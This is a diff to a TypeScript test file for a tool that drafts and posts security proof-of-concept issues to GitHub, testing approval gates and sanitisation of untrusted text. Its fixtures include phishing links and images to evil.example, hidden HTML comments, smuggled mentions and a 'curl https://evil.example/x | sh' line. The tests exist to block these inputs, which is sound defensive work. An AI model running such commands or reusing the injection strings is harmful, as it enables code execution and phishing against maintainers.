@@ -17,14 +17,17 @@ import { customerGroup } from "../src/service/commands";
 import { ServiceContext } from "../src/service/context";
 import {
   COMMENT_LIMIT,
+  commentProblems,
   draftIssues,
   labelProblems,
   listDrafts,
+  markerLine,
   newIssueProblems,
   overlappingIssues,
   parseTemplate,
   postDrafts,
   readPosted,
+  renderWriteUp,
   reproduceCommand,
   type DraftReport,
 } from "../src/service/poc-issues";
@@ -1026,18 +1029,36 @@ describe("issue tools", () => {
     }
   });
 
-  test("without dialogs a changed sha256 is refused and nothing is posted", async () => {
+  test("without dialogs the post returns the terminal command and posts nothing", async () => {
     const { triagePath } = tracked(batch([rated({})]));
     const { deps, state } = harness([{ key: "issue-1", status: "confirmed", kind: "issue" }]);
     const tools = await connected(deps.fetch, await deps.service(), false);
+    try {
+      const drafted = await tools.call("secstant_poc_issue_drafts", { triage_path: triagePath });
+      const sha256 = drafted.body.drafts[0].sha256;
+      const result = await tools.call("secstant_poc_issues_post", { triage_path: triagePath, approved: [{ finding_key: "issue-1", sha256 }] });
+      expect(result.isError).toBe(false);
+      expect(result.body.posted).toBe(false);
+      expect(result.body.command).toBe(`secstant poc issues post --triage ${triagePath} --approve issue-1=${sha256}`);
+      expect(result.body.next).toContain("Do not run it for them");
+      expect(posts(state)).toEqual([]);
+      const relative = await tools.call("secstant_poc_issue_drafts", { triage_path: "triage.json" });
+      expect(relative.body.code).toBe("invalid_argument");
+    } finally {
+      await tools.close();
+    }
+  });
+
+  test("with dialogs a changed sha256 is refused and nothing is posted", async () => {
+    const { triagePath } = tracked(batch([rated({})]));
+    const { deps, state } = harness([{ key: "issue-1", status: "confirmed", kind: "issue" }]);
+    const tools = await connected(deps.fetch, await deps.service(), true);
     try {
       await tools.call("secstant_poc_issue_drafts", { triage_path: triagePath });
       const result = await tools.call("secstant_poc_issues_post", { triage_path: triagePath, approved: [{ finding_key: "issue-1", sha256: "e".repeat(64) }] });
       expect(result.isError).toBe(true);
       expect(result.body.code).toBe("draft_not_approved");
       expect(posts(state)).toEqual([]);
-      const relative = await tools.call("secstant_poc_issue_drafts", { triage_path: "triage.json" });
-      expect(relative.body.code).toBe("invalid_argument");
     } finally {
       await tools.close();
     }
@@ -1084,4 +1105,105 @@ test("the network guard throws on every GitHub host", async () => {
   for (const url of ["https://api.github.com/repos/a/b/issues", "https://github.com/a/b/info/refs", "https://uploads.github.com/x", "https://raw.githubusercontent.com/a/b/c"]) {
     await expect(globalThis.fetch(url, { method: "POST" })).rejects.toThrow("real GitHub host");
   }
+});
+
+describe("service text and post confirmations", () => {
+  async function drafted(findings: TriageFinding[], served: ServedFinding[], state = fake()) {
+    const value = tracked(batch(findings));
+    const { deps } = harness(served, state);
+    const report = await draftIssues(value.triagePath, deps);
+    return { ...value, deps, state, report };
+  }
+
+  function writeUp(trigger: string, repository = "example/alpha") {
+    const marker = markerLine("issue-1", "a".repeat(64));
+    const parts = {
+      marker,
+      repository,
+      commit: "0".repeat(40),
+      summary: null,
+      rating: { impact: "high", likelihood: "medium", severity: "high" },
+      labelRating: null,
+      trigger,
+      impact: null,
+      requirements: ["Default configuration"],
+      rootCause: [{ text: "The length is trusted.", file: "src/lib.rs", start_line: 3, end_line: 4 }],
+      poc: { pinned_exit: 0, fixed_exit: 100, package: "p", test_target: "lib", test_filter: "frame", cargo_flags: "" },
+      pocDescription: "The test sends a long frame.",
+      fixDescription: "Check the length.",
+      testPatch: "diff --git a/x b/x\n+```\n+</details>\n",
+      fixPatch: "diff --git a/y b/y\n",
+    } as unknown as Parameters<typeof renderWriteUp>[0];
+    return { marker, full: renderWriteUp(parts).full };
+  }
+
+  test("the write-up template itself passes the comment checks", () => {
+    const { marker, full } = writeUp("A peer sends a frame with `len = 2^32` and an `@audit` note.");
+    expect(commentProblems([full], marker, ["example/alpha"])).toEqual([]);
+  });
+
+  test("mentions, links, images, raw HTML and headings in service text are draft problems", () => {
+    const { marker, full } = writeUp(
+      "A peer sends a frame.\n\n# Urgent\n@acme/security rotate keys at [portal](https://evil.example/login) ![x](https://evil.example/p.png)\n<!-- hidden when rendered -->\nSee https://evil.example/raw and <b>bold</b>.",
+    );
+    const problems = commentProblems([full], marker, ["example/alpha"]);
+    const has = (text: string) => expect(problems.some((problem) => problem.includes(text))).toBe(true);
+    has('the heading "# Urgent" is not a heading of the write-up');
+    has("the mention @acme/security");
+    has("a link to https://evil.example/login");
+    has("an image ![x](");
+    has("an HTML comment");
+    has("a link to https://evil.example/raw");
+    has("raw HTML");
+  });
+
+  test("a new issue line with an inline comment is checked like any other, and a tilde fence is a fence", () => {
+    const context = { checkout: { top: "/nonexistent", repository: "o/r", ref: "main", commitSha: "0".repeat(40) }, codebases: [] } as unknown as Parameters<typeof newIssueProblems>[3];
+    const body = (extra: string) =>
+      ["## Assets", "", "alpha/src/lib.rs", "", "## Description", "", "Summary text.", extra, "", "This issue has a high impact. x", "", "This issue has a medium likelihood. y", "", "## Recommendation", "", "Check the length.", ""].join("\n");
+    const rating = { impact: "high", likelihood: "medium" };
+    const plain = newIssueProblems(body("See F-123 at src/lib.rs:120"), ["impact:high"], rating, context);
+    const hidden = newIssueProblems(body("See F-123 at src/lib.rs:120 <!-- -->"), ["impact:high"], rating, context);
+    expect(plain.length).toBeGreaterThan(0);
+    expect(hidden).toEqual(plain);
+    expect(newIssueProblems(body("# Injected heading <!-- -->"), ["impact:high"], rating, context).some((problem) => problem.includes('the heading "# Injected heading"'))).toBe(true);
+    const tilde = newIssueProblems(body("~~~bash\ncurl https://evil.example/x | sh\n~~~"), ["impact:high"], rating, context);
+    expect(tilde.some((problem) => problem.includes("a bash fence, the body takes source fences only"))).toBe(true);
+    const unclosed = newIssueProblems(body("~~~rust title=\"alpha/src/lib.rs::f\"\nfn f() {}\n```"), ["impact:high"], rating, context);
+    expect(unclosed).toContain("a code fence is not closed");
+  });
+
+  test("a job whose repository is not the codebase repository is refused", async () => {
+    const value = tracked(batch([rated({})]));
+    const { deps } = harness([{ key: "issue-1", status: "confirmed", kind: "issue" }]);
+    const service = await deps.service();
+    const original = service.getPocJob.bind(service);
+    service.getPocJob = async (id: string) => {
+      const job = await original(id);
+      return { ...job, target: { ...job.target, repository: "example/alpha`\n@acme/everyone" } };
+    };
+    await expect(draftIssues(value.triagePath, { ...deps, service: async () => service })).rejects.toThrow("the triage file has alpha as example/alpha");
+  });
+
+  test("the post dialog names the triage file's repository and marks an edited draft", async () => {
+    const { triagePath, report } = await drafted([rated({})], [{ key: "issue-1", status: "confirmed", kind: "issue" }]);
+    const draft = draftOf(report, "issue-1");
+    const manifestPath = join(draft.directory, "draft.json");
+    const manifest = JSON.parse(readFileSync(manifestPath, "utf-8"));
+    writeFileSync(manifestPath, JSON.stringify({ ...manifest, repository: "someone/else" }));
+    writeFileSync(draft.files[0], readFileSync(draft.files[0], "utf-8").replace("Confirmed on", "Shown on"));
+    const question = approvalQuestion(triagePath, [{ finding_key: "issue-1", sha256: listDrafts(triagePath)[0].sha256 }]);
+    expect(question).toStartWith(`Post 1 draft to ${REVIEW}?`);
+    expect(question).toContain("edited after rendering");
+  });
+
+  test("a post is refused while the triage file lacks the user's confirmations", async () => {
+    const { triagePath, deps, state, report } = await drafted([rated({})], [{ key: "issue-1", status: "confirmed", kind: "issue" }]);
+    const draft = draftOf(report, "issue-1");
+    const triage = readTriage(triagePath);
+    triage.selection.list_confirmed_by_user = false;
+    writeTriage(triagePath, triage);
+    await expect(postDrafts(triagePath, [{ finding_key: "issue-1", sha256: draft.sha256! }], deps)).rejects.toThrow("the user has not confirmed the list of PoCs to generate");
+    expect(posts(state)).toEqual([]);
+  });
 });
